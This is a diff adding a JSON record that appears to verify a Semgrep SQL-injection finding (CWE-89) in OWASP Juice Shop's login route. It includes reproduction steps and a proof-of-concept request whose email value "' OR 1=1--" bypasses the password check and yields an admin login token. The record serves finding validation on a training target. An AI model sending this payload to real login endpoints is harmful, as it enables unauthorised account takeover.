@@ -1,0 +1,27 @@
+{
+  "target": "juice-shop",
+  "finding": {
+    "finding_id": "45229e86-8755-4c27-bf0c-33ed8dad2583",
+    "tool": "semgrep",
+    "rule_id": "javascript.sequelize.security.audit.sequelize-raw-query",
+    "cwe": "CWE-89",
+    "file": "routes/login.ts",
+    "start_line": 34,
+    "end_line": 34
+  },
+  "steps": [
+    "Start Juice Shop v20.3.0 locally and send POST /rest/user/login with the JSON body {\"email\": \"' OR 1=1--\", \"password\": \"anything\"}.",
+    "The email ends the string in the SQL query of routes/login.ts line 34, OR 1=1 makes the WHERE clause true for every user, and -- comments out the password check.",
+    "The answer is 200 with a login token for the first user in the Users table, admin@juice-sh.op, although no password was right."
+  ],
+  "poc": {
+    "requests": [
+      {
+        "method": "POST",
+        "path": "/rest/user/login",
+        "json": {"email": "' OR 1=1--", "password": "{{nonce}}"}
+      }
+    ],
+    "success": {"status": 200, "body_contains": "\"umail\":\"admin@juice-sh.op\""}
+  }
+}
